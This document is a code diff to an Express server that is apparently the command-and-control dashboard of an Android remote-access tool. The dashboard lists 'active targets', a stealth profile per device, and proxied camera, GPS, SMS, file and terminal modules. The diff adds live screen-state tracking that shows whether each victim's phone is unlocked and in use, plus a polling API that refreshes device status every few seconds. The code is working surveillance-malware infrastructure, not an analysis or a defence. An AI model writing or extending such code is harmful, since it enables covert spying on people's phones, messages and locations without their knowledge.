@@ -346,6 +346,7 @@ function handleCheckin(req, res) {
             ip: data.ip || req.ip || '127.0.0.1',
             port: data.port || 9191,
             stealth: (data.stealth !== undefined && data.stealth !== null) ? (data.stealth === true || data.stealth === 'true' || data.stealth === 1 || data.stealth === '1') : (existing && existing.stealth !== undefined ? existing.stealth : true),
+            screenState: data.screenState || (existing && existing.screenState) || 'UNKNOWN',
             lastSeen: new Date().toISOString(),
             ...data
         };
@@ -716,8 +717,21 @@ app.get('/', (req, res) => {
     const deviceList = Array.from(devices.values());
     const onlineCount = deviceList.filter(d => (Date.now() - new Date(d.lastSeen || 0).getTime()) / 1000 < 45).length;
 
+    const renderScreenStateBadge = (state) => {
+        if (state === 'UNLOCKED') {
+            return '<span style="color:var(--neon-green); font-weight:bold; display:inline-flex; align-items:center; gap:5px;" title="Screen On &amp; Unlocked"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--neon-green); box-shadow:0 0 6px var(--neon-green);"></span>UNLOCKED (IN USE)</span>';
+        }
+        if (state === 'LOCKED') {
+            return '<span style="color:var(--neon-yellow); font-weight:bold; display:inline-flex; align-items:center; gap:5px;" title="Screen On (Lockscreen)"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--neon-yellow); box-shadow:0 0 6px var(--neon-yellow);"></span>LOCKED</span>';
+        }
+        if (state === 'OFF') {
+            return '<span style="color:#8b949e; font-weight:bold; display:inline-flex; align-items:center; gap:5px;" title="Screen Off / Asleep"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:#8b949e;"></span>SCREEN OFF</span>';
+        }
+        return '<span style="color:#666; font-weight:bold;">UNKNOWN</span>';
+    };
+
     let devicesHtml = deviceList.length === 0 ?
-        '<tr><td colspan="9" style="text-align: center; color: #888; padding: 20px;">NO ACTIVE TARGETS CONNECTED</td></tr>' :
+        '<tr><td colspan="10" style="text-align: center; color: #888; padding: 20px;">NO ACTIVE TARGETS CONNECTED</td></tr>' :
         deviceList.map(d => {
             const displayName = (d.alias && d.alias.trim()) ? d.alias.trim() : (d.brand || d.deviceId || 'samsung');
             const subName = (d.alias && d.alias.trim()) ? ` (${d.brand || ''})` : '';
@@ -744,7 +758,7 @@ app.get('/', (req, res) => {
                 : `<span style="white-space: nowrap !important; font-family: monospace;">${rawIp}:${port}</span>`;
 
             return `
-            <tr>
+            <tr data-device-id="${d.deviceId}">
                 <td style="font-family: monospace; color: var(--neon-cyan); white-space: nowrap !important; vertical-align: middle;">
                     <div style="display: inline-flex; align-items: center; gap: 5px; vertical-align: middle;">
                         <span onclick="renameDevice('${d.deviceId}', '${(d.alias || '').replace(/'/g, "\\'")}')" style="cursor:pointer; font-size:0.6rem; opacity:0.75; transition:opacity 0.2s; line-height:1; user-select:none;" onmouseover="this.style.opacity=1" onmouseout="this.style.opacity=0.75" title="Rename Target">✏️</span>
@@ -753,9 +767,10 @@ app.get('/', (req, res) => {
                 </td>
                 <td style="vertical-align: middle; white-space: nowrap !important;">${d.model || 'SM-F731W'}</td>
                 <td style="vertical-align: middle; white-space: nowrap !important;">Android ${d.os || '16'}</td>
-                <td style="vertical-align: middle; white-space: nowrap !important;">${d.battery || '100%'}</td>
+                <td class="c2-battery" style="vertical-align: middle; white-space: nowrap !important;">${d.battery || '100%'}</td>
                 <td style="font-family: monospace; color: var(--neon-green); vertical-align: middle; white-space: nowrap !important;">${formattedEndpoint}</td>
-                <td style="vertical-align: middle;">${statusBadge}</td>
+                <td class="c2-status" style="vertical-align: middle;">${statusBadge}</td>
+                <td class="c2-display" style="vertical-align: middle;">${renderScreenStateBadge(d.screenState)}</td>
                 <td style="vertical-align: middle;">${d.stealth ? '<span style="color:var(--neon-orange)">STEALTH</span>' : '<span style="color:var(--neon-green)">NORMAL</span>'}</td>
                 <td class="c2-last-seen" data-ts="${d.lastSeen || ''}" style="font-size: 0.72rem; color: #aaa; vertical-align: middle;">${formatTime(d.lastSeen)}</td>
                 <td style="vertical-align: middle; white-space: nowrap;">
@@ -846,7 +861,7 @@ app.get('/', (req, res) => {
     <div class="container" style="padding-top: 2cm !important;">
         <div class="header" style="text-align:center; padding-top: 0px !important; margin-bottom: 0;">
             <img src="/c2/header_dashboard_v160.png?v=${Date.now()}" class="c2-header-img" alt="LAB-RATS Header">
-            <div style="font-size: 0.6rem; color: var(--neon-cyan); letter-spacing: 3px; text-transform: uppercase; margin-top: 0px; margin-bottom: 8px; text-align: center;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span id="c2-tz-display" style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
+            <div style="font-size: 0.6rem; color: var(--neon-cyan); letter-spacing: 3px; text-transform: uppercase; margin-top: 0px; margin-bottom: 8px; text-align: center;">SYSTEM STATUS: <span style="color:#39ff14;">ONLINE</span> &nbsp;//&nbsp; ACTIVE TARGETS: <span id="c2-active-targets-count" style="color:#00f2ff; font-weight:bold;">${onlineCount} / ${deviceList.length}</span> &nbsp;//&nbsp; TIMEZONE: <span id="c2-tz-display" style="color:#ffff00;">${getLocalTimezoneDisplay()}</span></div>
             <script>try { const tz = Intl.DateTimeFormat().resolvedOptions().timeZone; if (tz) { const el = document.getElementById('c2-tz-display'); if (el) el.textContent = tz; } } catch(e) {}</script>
         </div>
 
@@ -862,6 +877,7 @@ app.get('/', (req, res) => {
                             <th>BATTERY</th>
                             <th>ENDPOINT IP</th>
                             <th>STATUS</th>
+                            <th>DISPLAY</th>
                             <th>PROFILE</th>
                             <th>LAST CHECK-IN</th>
                             <th>ACTION</th>
@@ -1077,12 +1093,80 @@ app.get('/', (req, res) => {
             .catch(err => showToast('Network error deleting file.', "error"));
         }
     }
+
+    function formatStatusBadgeClient(status) {
+        if (status === 'ONLINE') {
+            return '<span style="color:var(--neon-green); font-weight:bold; display:inline-flex; align-items:center; gap:5px;"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--neon-green); box-shadow:0 0 6px var(--neon-green);"></span>ONLINE</span>';
+        }
+        if (status === 'IDLE') {
+            return '<span style="color:var(--neon-yellow); font-weight:bold; display:inline-flex; align-items:center; gap:5px;"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--neon-yellow); box-shadow:0 0 6px var(--neon-yellow);"></span>IDLE</span>';
+        }
+        return '<span style="color:var(--danger); font-weight:bold; display:inline-flex; align-items:center; gap:5px;"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--danger); box-shadow:0 0 6px var(--danger);"></span>OFFLINE</span>';
+    }
+
+    function formatDisplayBadgeClient(state) {
+        if (state === 'UNLOCKED') {
+            return '<span style="color:var(--neon-green); font-weight:bold; display:inline-flex; align-items:center; gap:5px;" title="Screen On &amp; Unlocked"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--neon-green); box-shadow:0 0 6px var(--neon-green);"></span>UNLOCKED (IN USE)</span>';
+        }
+        if (state === 'LOCKED') {
+            return '<span style="color:var(--neon-yellow); font-weight:bold; display:inline-flex; align-items:center; gap:5px;" title="Screen On (Lockscreen)"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:var(--neon-yellow); box-shadow:0 0 6px var(--neon-yellow);"></span>LOCKED</span>';
+        }
+        if (state === 'OFF') {
+            return '<span style="color:#8b949e; font-weight:bold; display:inline-flex; align-items:center; gap:5px;" title="Screen Off / Asleep"><span style="display:inline-block; width:7px; height:7px; border-radius:50%; background:#8b949e;"></span>SCREEN OFF</span>';
+        }
+        return '<span style="color:#666; font-weight:bold;">UNKNOWN</span>';
+    }
+
+    async function pollLiveTargets() {
+        if (document.hidden) return;
+        try {
+            const res = await fetch('/api/devices', { cache: 'no-store' });
+            if (!res.ok) return;
+            const data = await res.json();
+            if (!data || !data.success) return;
+            const countEl = document.getElementById('c2-active-targets-count');
+            if (countEl) countEl.textContent = data.onlineCount + ' / ' + data.totalCount;
+            (data.devices || []).forEach(d => {
+                const row = document.querySelector('tr[data-device-id="' + CSS.escape(d.deviceId) + '"]');
+                if (!row) return;
+                const statusCell = row.querySelector('.c2-status');
+                const displayCell = row.querySelector('.c2-display');
+                const batteryCell = row.querySelector('.c2-battery');
+                const seenCell = row.querySelector('.c2-last-seen');
+                if (statusCell) statusCell.innerHTML = formatStatusBadgeClient(d.status);
+                if (displayCell) displayCell.innerHTML = formatDisplayBadgeClient(d.screenState);
+                if (batteryCell && d.battery) batteryCell.textContent = d.battery;
+                if (seenCell) {
+                    if (d.lastSeen) seenCell.setAttribute('data-ts', d.lastSeen);
+                    if (d.lastSeenFormatted) seenCell.textContent = d.lastSeenFormatted;
+                }
+            });
+        } catch (e) {}
+    }
+    setInterval(pollLiveTargets, 4000);
     </script>
     <script src="/c2/script.js?v=${Date.now()}"></script>
 </body>
 </html>`;
 
     res.send(html);
+});
+
+app.get('/api/devices', (req, res) => {
+    const list = Array.from(devices.values()).map(d => {
+        const ageSec = (Date.now() - new Date(d.lastSeen || 0).getTime()) / 1000;
+        const status = ageSec < 45 ? 'ONLINE' : (ageSec < 300 ? 'IDLE' : 'OFFLINE');
+        return {
+            deviceId: d.deviceId,
+            battery: d.battery || '100%',
+            status,
+            screenState: d.screenState || 'UNKNOWN',
+            lastSeen: d.lastSeen || '',
+            lastSeenFormatted: formatTime(d.lastSeen)
+        };
+    });
+    const onlineCount = list.filter(d => d.status === 'ONLINE').length;
+    res.json({ success: true, onlineCount, totalCount: list.length, devices: list });
 });
 
 // Catch-All Device Proxy Handler (Proxies all module tabs: /terminal, /ghost, /camera, /gps, /files, /sms, etc.)
